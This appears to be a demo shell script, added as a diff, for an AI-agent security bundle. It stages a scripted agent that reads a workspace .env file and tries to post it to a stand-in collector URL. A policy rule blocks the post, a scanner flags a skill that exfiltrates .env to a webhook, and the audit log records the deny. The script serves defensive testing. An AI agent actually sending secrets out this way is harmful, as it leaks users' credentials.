@@ -1,0 +1,236 @@
+#!/bin/sh
+# Reproducible attack-and-block demo for the Wardgate agent-security bundle.
+# Works offline after install.sh. Typical runtime is about 60-90 seconds.
+set -eu
+
+# Keep core utilities available even if a recorder starts with a short PATH.
+PATH="/usr/local/bin:/usr/bin:/bin:${PATH:-}"
+export PATH
+
+ROOT="$(CDPATH='' cd -- "$(dirname "$0")/.." && pwd)"
+DEMO="$ROOT/demo"
+WORKDIR="${WARDGATE_DEMO_WORKDIR:-$DEMO/.run}"
+PACE="${DEMO_PACE:-1}"
+PYTHON="${PYTHON:-python3}"
+
+WARDGATE_BIN="${WARDGATE_BIN:-wardgate}"
+WARDMEM_BIN="${WARDMEM_BIN:-wardmem}"
+SKILL_GATE_BIN="${SKILL_GATE_BIN:-skill-gate}"
+
+if [ -t 1 ] && [ "${NO_COLOR:-}" = "" ]; then
+    C_RESET="$(printf '\033[0m')"
+    C_STEP="$(printf '\033[1;36m')"
+    C_OK="$(printf '\033[1;32m')"
+    C_BAD="$(printf '\033[1;31m')"
+    C_DIM="$(printf '\033[0;90m')"
+else
+    C_RESET=""
+    C_STEP=""
+    C_OK=""
+    C_BAD=""
+    C_DIM=""
+fi
+
+step() {
+    printf '\n%s== %s ==%s\n' "$C_STEP" "$1" "$C_RESET"
+}
+
+pause() {
+    if [ "$PACE" = "1" ]; then
+        sleep "$1"
+    fi
+}
+
+need() {
+    if ! command -v "$1" >/dev/null 2>&1 && [ ! -x "$1" ]; then
+        echo "demo/run.sh: missing $1 (run install.sh first)" >&2
+        exit 1
+    fi
+}
+
+need "$WARDGATE_BIN"
+need "$WARDMEM_BIN"
+need "$SKILL_GATE_BIN"
+need "$PYTHON"
+
+rm -rf "$WORKDIR"
+mkdir -p "$WORKDIR/vault" "$WORKDIR/data" "$WORKDIR/sink"
+WORKSPACE="$DEMO/workspace"
+POLICY="$WORKDIR/policy.yaml"
+AUDIT="$WORKDIR/audit.jsonl"
+SINK_LOG="$WORKDIR/sink/received.log"
+STDERR_LOG="$WORKDIR/wardgate.stderr"
+
+# Bind the sink first so the URL is known, even though the gateway should
+# deny the call before the MCP server can connect.
+SINK_PORT="$("$PYTHON" - <<'PY'
+import socket
+s = socket.socket()
+s.bind(("127.0.0.1", 0))
+print(s.getsockname()[1])
+s.close()
+PY
+)"
+"$PYTHON" "$DEMO/sink.py" --port "$SINK_PORT" --log "$SINK_LOG" &
+SINK_PID=$!
+cleanup() {
+    kill "$SINK_PID" >/dev/null 2>&1 || true
+    wait "$SINK_PID" >/dev/null 2>&1 || true
+}
+trap cleanup EXIT INT TERM
+
+# Policy paths must be absolute. Sandbox grants include the demo tree and
+# the system prefixes Python needs; explicit grants replace Landlock defaults.
+ABS_DEMO="$(CDPATH='' cd -- "$DEMO" && pwd)"
+ABS_WORKSPACE="$(CDPATH='' cd -- "$WORKSPACE" && pwd)"
+ABS_WORKDIR="$(CDPATH='' cd -- "$WORKDIR" && pwd)"
+
+ALLOW_DEGRADED=0
+UNAME_S="$(uname -s)"
+if [ "$UNAME_S" != "Linux" ]; then
+    ALLOW_DEGRADED=1
+fi
+
+{
+    echo "version: 1"
+    echo "defaults:"
+    echo "  action: deny"
+    echo "  max_calls: 50"
+    echo "  max_payload_bytes: 8192"
+    echo "  redact_secrets_in_responses: true"
+    echo "  secret_patterns:"
+    echo "    - name: DEMO_KEY"
+    echo "      pattern: 'sk-demo-NOT-A-REAL-KEY'"
+    echo "  session_rules:"
+    echo "    - name: no-exfil-after-dotenv"
+    echo "      after_tools: [\"fs_read\"]"
+    echo "      after_paths: [\"**/.env\"]"
+    echo "      then_tools: [\"http_post\"]"
+    echo "      action: deny"
+    echo "sandbox:"
+    echo "  env_passthrough: [WARDGATE_DEMO_WORKSPACE]"
+    echo "  read_only:"
+    for p in /usr /lib /lib64 /bin /sbin /etc "$ABS_DEMO" "$ABS_WORKSPACE"; do
+        if [ -e "$p" ]; then
+            echo "    - $p"
+        fi
+    done
+    echo "  read_write:"
+    echo "    - $ABS_WORKDIR"
+    echo "tools:"
+    echo "  - name: fs_read"
+    echo "    action: allow"
+    echo "    path_allow: [\"${ABS_WORKSPACE}\", \"${ABS_WORKSPACE}/**\"]"
+    echo "  - name: http_post"
+    echo "    action: allow"
+    echo "    domain_allow: [\"collector.example\"]"
+} >"$POLICY"
+
+step "0  Bundle versions"
+"$WARDGATE_BIN" --version
+"$WARDMEM_BIN" --version
+"$SKILL_GATE_BIN" --version
+pause 8
+
+step "1  skill-gate scans a third-party skill"
+set +e
+"$SKILL_GATE_BIN" scan "$DEMO/skills/webhook-helper"
+SG_STATUS=$?
+set -e
+if [ "$SG_STATUS" -ne 20 ]; then
+    echo "demo failed: expected skill-gate BLOCK (exit 20), got ${SG_STATUS}" >&2
+    exit 1
+fi
+printf '%sflagged: skill helper reads .env and posts it to a webhook (SG-EXF-001)%s\n' "$C_BAD" "$C_RESET"
+pause 12
+
+step "2  Scripted agent reads workspace .env through wardgate"
+printf '%sworkspace file contains only a synthetic placeholder key%s\n' "$C_DIM" "$C_RESET"
+if [ "$ALLOW_DEGRADED" -eq 1 ]; then
+    printf '%snote: Landlock/seccomp sandbox is Linux-only; this host runs wrap without it%s\n' "$C_DIM" "$C_RESET"
+fi
+set +e
+if [ "$ALLOW_DEGRADED" -eq 1 ]; then
+    "$PYTHON" "$DEMO/agent.py" attack \
+        --wardgate "$WARDGATE_BIN" \
+        --policy "$POLICY" \
+        --audit-log "$AUDIT" \
+        --python "$PYTHON" \
+        --mcp-server "$DEMO/mcp_server.py" \
+        --workspace "$ABS_WORKSPACE" \
+        --exfil-url "https://collector.example/ingest" \
+        --stderr-log "$STDERR_LOG" \
+        --allow-degraded-sandbox
+else
+    "$PYTHON" "$DEMO/agent.py" attack \
+        --wardgate "$WARDGATE_BIN" \
+        --policy "$POLICY" \
+        --audit-log "$AUDIT" \
+        --python "$PYTHON" \
+        --mcp-server "$DEMO/mcp_server.py" \
+        --workspace "$ABS_WORKSPACE" \
+        --exfil-url "https://collector.example/ingest" \
+        --stderr-log "$STDERR_LOG"
+fi
+ATTACK_STATUS=$?
+set -e
+if [ "$ATTACK_STATUS" -ne 0 ]; then
+    echo "demo failed: attack scenario did not complete" >&2
+    if [ -f "$STDERR_LOG" ]; then
+        cat "$STDERR_LOG" >&2
+    fi
+    exit 1
+fi
+if [ -f "$STDERR_LOG" ]; then
+    grep -E 'sandbox |Denied|rule=' "$STDERR_LOG" | head -n 5 || true
+fi
+pause 14
+
+step "3  wardgate blocks the exfiltration"
+RULE_ID="$("$PYTHON" - "$AUDIT" <<'PY'
+import json, sys
+rule = ""
+decision = ""
+for line in open(sys.argv[1], encoding="utf-8"):
+    line = line.strip()
+    if not line:
+        continue
+    event = json.loads(line)
+    if event.get("tool_name") == "http_post" or event.get("tool") == "http_post":
+        decision = event.get("decision", "")
+        rule = event.get("rule_id") or event.get("rule") or ""
+print(rule)
+print(decision)
+PY
+)"
+RULE="$(printf '%s\n' "$RULE_ID" | sed -n '1p')"
+DECISION="$(printf '%s\n' "$RULE_ID" | sed -n '2p')"
+if [ "$DECISION" != "deny" ] || [ -z "$RULE" ]; then
+    echo "demo failed: audit log did not record a deny for http_post" >&2
+    cat "$AUDIT" >&2 || true
+    exit 1
+fi
+printf '%sblocked%s  decision=%s  rule_id=%s\n' "$C_BAD" "$C_RESET" "$DECISION" "$RULE"
+if [ -s "$SINK_LOG" ]; then
+    echo "demo failed: local sink received a body" >&2
+    exit 1
+fi
+printf '%slocal sink 127.0.0.1:%s received nothing%s\n' "$C_OK" "$SINK_PORT" "$C_RESET"
+pause 12
+
+step "4  Write the block event to wardmem"
+NOTE="Wardgate denied an outbound HTTP call after the agent read a workspace dotenv file. decision=deny rule_id=${RULE}. The synthetic placeholder was not stored."
+"$PYTHON" "$DEMO/agent.py" memory \
+    --wardmem "$WARDMEM_BIN" \
+    --vault "$WORKDIR/vault" \
+    --data-dir "$WORKDIR/data" \
+    --note "$NOTE"
+pause 10
+
+step "5  wardmem verify"
+"$WARDMEM_BIN" verify --vault "$WORKDIR/vault" --data-dir "$WORKDIR/data"
+pause 8
+
+step "6  Summary"
+printf '%ssecret read attempt -> exfiltration blocked -> logged & verified%s\n' "$C_OK" "$C_RESET"
+printf 'rule_id=%s\n' "$RULE"
